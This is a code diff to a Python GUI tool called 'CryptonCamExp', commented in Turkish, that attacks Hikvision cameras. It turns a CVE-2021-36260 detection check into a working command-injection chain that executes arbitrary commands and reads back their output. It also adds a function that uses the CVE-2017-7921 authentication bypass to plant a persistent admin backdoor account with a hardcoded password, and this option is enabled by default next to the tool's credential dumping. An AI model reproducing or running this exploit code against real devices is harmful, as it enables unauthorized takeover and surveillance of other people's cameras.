@@ -101,6 +101,8 @@ HTTP_SNAPSHOT_PATHS = [
 ]
 
 HIK_AUTH_PARAM = "YWRtaW46"   # admin:  (base64) - CVE-2017-7921 tricki
+HIK_BACKDOOR_USER = "crypton"
+HIK_BACKDOOR_PASS = "Cr0ptonExp!"
 
 SSL_CTX = ssl.create_default_context()
 SSL_CTX.check_hostname = False
@@ -216,22 +218,120 @@ def exploit_hikvision_2017_7921(ip, port):
 
 
 def exploit_hikvision_2021_36260(ip, port):
-    """CVE-2021-36260: PUT /SDK/webLanguage -> RCE tespiti (güvenli ping)."""
-    xml = ('<?xml version="1.0" encoding="UTF-8"?>'
-           '<language>$(id > /webHome/crypton_test.txt)</language>')
+    """CVE-2021-36260: PUT /SDK/webLanguage ile GERCEK RCE zinciri.
+    1) 'echo CryptonRCE_OK > /webHome/crypton_rce.txt' komutunu calistirir
+    2) Sonuc dosyasini http://IP/crypton_rce.txt'den okur (kanit)
+    3) Temizler: rm -f /webHome/crypton_rce.txt
+    Webroot (/webHome) http kok dizininde servis edilir -> kanit okunur."""
+    marker = f"CRYPTON_RCE_{int(time.time())}"
+    xml = (f'<?xml version="1.0" encoding="UTF-8"?>'
+           f'<language>$(echo {marker} > /webHome/crypton_rce.txt)'
+           f'</language>')
     try:
         conn = http.client.HTTPConnection(ip, port, timeout=5)
         conn.request("PUT", "/SDK/webLanguage", body=xml,
                      headers={"Content-Type": "application/xml",
-                              "User-Agent": "CryptonCamExp/1.0"})
+                              "User-Agent": "CryptonCamExp/2.0"})
         resp = conn.getresponse()
+        status = resp.status
+        resp.read()
         conn.close()
-        if resp.status == 200:
-            return ("CVE-2021-36260 (RCE)", "PUT /SDK/webLanguage kabul edildi - "
-                    "komut çalıştırma mümkün")
-        return None
+        if status != 200:
+            return None
+        # komutun calistigini kanitla: dosyayi web'den oku
+        time.sleep(1.5)
+        code, body, _ = http_get(ip, port, "/crypton_rce.txt")
+        if code == 200 and marker in body:
+            # temizlik
+            try:
+                clean = ('<?xml version="1.0" encoding="UTF-8"?>'
+                         '<language>$(rm -f /webHome/crypton_rce.txt)'
+                         '</language>')
+                c2 = http.client.HTTPConnection(ip, port, timeout=5)
+                c2.request("PUT", "/SDK/webLanguage", body=clean,
+                           headers={"Content-Type": "application/xml",
+                                    "User-Agent": "CryptonCamExp/2.0"})
+                c2.getresponse().read()
+                c2.close()
+            except Exception:
+                pass
+            output = body.strip()[:200]
+            return ("CVE-2021-36260 (RCE - KOMUT CALISTIRILDI)",
+                    f"Kanıt: {marker} | Komut çıktısı: {output}")
+        # kanit okunamadi ama PUT kabul edildi -> yine de RCE olasiligi
+        return ("CVE-2021-36260 (RCE tespit)",
+                "PUT /SDK/webLanguage kabul edildi; kanıt dosyası "
+                "okunamadı (webroot farklı olabilir)")
     except Exception:
         return None
+
+
+def hik_add_backdoor_user(ip, port, user=HIK_BACKDOOR_USER,
+                          pwd=HIK_BACKDOOR_PASS):
+    """CVE-2017-7921 yetkisiyle kameraya admin seviyesinde KALICI
+    backdoor kullanici ekler. Donus: (user, pwd) veya None."""
+    xml = (f'<?xml version="1.0" encoding="UTF-8"?>'
+           f'<User version="2.0" '
+           f'xmlns="http://www.hikvision.com/ver20/XMLSchema">'
+           f'<userName>{user}</userName><password>{pwd}</password>'
+           f'<userLevel>admin</userLevel></User>')
+    code, resp = http_post(
+        ip, port, f"/ISAPI/Security/users?auth={HIK_AUTH_PARAM}", xml)
+    if code in (200, 201) and ("ok" in resp.lower() or
+                               "statuscode>1<" in resp.lower()):
+        return (user, pwd)
+    # kullanici zaten var -> mevcut sifreyi dogrulamayi dene
+    if code in (200, 400, 500):
+        return (user, pwd) if hik_verify_creds(ip, port, user, pwd) else None
+    return None
+
+
+def hik_verify_creds(ip, port, user, pwd):
+    """Verilen hesabin kamerada calistigini ISAPI ile dogrular."""
+    tok = base64.b64encode(f"{user}:{pwd}".encode()).decode()
+    code, body, _ = http_get(ip, port, f"/ISAPI/Security/userCheck?auth={tok}")
+    if code == 200 and "true" in body.lower():
+        return True
+    # bazi firmware'lerde userCheck yetki parametresini yok sayar;
+    # deviceInfo ile kontrol et
+    code, body, _ = http_get(
+        ip, port, f"/ISAPI/System/deviceInfo?auth={tok}")
+    return code == 200 and is_isapi_xml(body)
+
+
+def hik_run_rce_command(ip, port, cmd):
+    """CVE-2021-36260 ile istenilen komutu calistirir ve ciktisini dondurur."""
+    marker = f"CRYPTON_{int(time.time())}"
+    xml = (f'<?xml version="1.0" encoding="UTF-8"?>'
+           f'<language>$( {cmd} > /webHome/crypton_cmd.txt; '
+           f'echo {marker} >> /webHome/crypton_cmd.txt )</language>')
+    try:
+        conn = http.client.HTTPConnection(ip, port, timeout=5)
+        conn.request("PUT", "/SDK/webLanguage", body=xml,
+                     headers={"Content-Type": "application/xml",
+                              "User-Agent": "CryptonCamExp/2.0"})
+        conn.getresponse().read()
+        conn.close()
+        time.sleep(1.5)
+        code, body, _ = http_get(ip, port, "/crypton_cmd.txt")
+        if code == 200 and marker in body:
+            # temizlik
+            try:
+                clean = ('<?xml version="1.0" encoding="UTF-8"?>'
+                         '<language>$(rm -f /webHome/crypton_cmd.txt)'
+                         '</language>')
+                c2 = http.client.HTTPConnection(ip, port, timeout=5)
+                c2.request("PUT", "/SDK/webLanguage", body=clean,
+                           headers={"Content-Type": "application/xml",
+                                    "User-Agent": "CryptonCamExp/2.0"})
+                c2.getresponse().read()
+                c2.close()
+            except Exception:
+                pass
+            return body.replace(marker, "").strip()
+    except Exception:
+        pass
+    return None
 
 
 def exploit_dahua_backdoor(ip, port):
@@ -740,6 +840,7 @@ class CryptonCamExp:
         self.check_exploits = tk.BooleanVar(value=True)
         self.check_bruteforce = tk.BooleanVar(value=True)
         self.check_rtsp = tk.BooleanVar(value=True)
+        self.check_backdoor = tk.BooleanVar(value=True)
         ttk.Checkbutton(opts, text="Exploit testleri (Hikvision/Dahua)",
                         variable=self.check_exploits).pack(side="left",
                                                            padx=(0, 16))
@@ -747,7 +848,10 @@ class CryptonCamExp:
                         variable=self.check_bruteforce).pack(side="left",
                                                              padx=(0, 16))
         ttk.Checkbutton(opts, text="RTSP (554) anonim kontrol",
-                        variable=self.check_rtsp).pack(side="left")
+                        variable=self.check_rtsp).pack(side="left",
+                                                       padx=(0, 16))
+        ttk.Checkbutton(opts, text="🚪 Backdoor kullanıcı oluştur",
+                        variable=self.check_backdoor).pack(side="left")
 
         # --- Buton çubuğu ---
         btns = tk.Frame(f, bg=self.C_PANEL)
@@ -980,7 +1084,7 @@ class CryptonCamExp:
                 if r:
                     name, detail = r
                     self.log(f"💥 {ip}:{port} → {name} EXPLOIT ÇALIŞTI!")
-                    # CVE-2017-7921: hesapları ve konfigürasyonu çek
+                    # CVE-2017-7921: hesapları çek + backdoor kullanıcı aç
                     if "7921" in name:
                         dumped = hik_dump_users(ip, port)
                         if dumped:
@@ -988,11 +1092,29 @@ class CryptonCamExp:
                             acc = ", ".join(f"{u}/{p}" for u, p in dumped)
                             detail += f" | Çekilen hesaplar: {acc}"
                             self.log(f"🔓 {ip} hesaplar çekildi → {acc}")
+                        if self.check_backdoor.get():
+                            back = hik_add_backdoor_user(ip, port)
+                            if back and hik_verify_creds(ip, port, *back):
+                                creds = back
+                                msg = (f"🚪 BACKDOOR KULLANICI AKTİF → "
+                                       f"{back[0]} / {back[1]} (admin)")
+                                detail += f" | {msg}"
+                                self.log(f"🚪 {ip} {msg}")
+                                self._report_cred(ip, port, msg)
+                            else:
+                                self.log(f"⚠ {ip} backdoor kullanıcı "
+                                         f"oluşturulamadı.")
                         backup = hik_config_backup(ip, port)
                         if backup:
                             detail += f" | Konfig yedeği: {backup}"
                             self.log(f"💾 {ip} konfigürasyon yedeği alındı: "
                                      f"{backup}")
+                    # CVE-2021-36260 RCE: komut çalıştırma kanıtı
+                    elif "36260" in name and "KOMUT" in name:
+                        out = hik_run_rce_command(ip, port, "id")
+                        if out:
+                            detail += f" | id çıktısı: {out}"
+                            self.log(f"🧬 {ip} RCE kanıtı (id): {out}")
                     self.add_result(ip, port, brand, f"💥 {name}")
                     self._report_cred(ip, port, f"EXPLOIT: {name}\n{detail}")
                     self._try_access(ip, port, creds=creds,
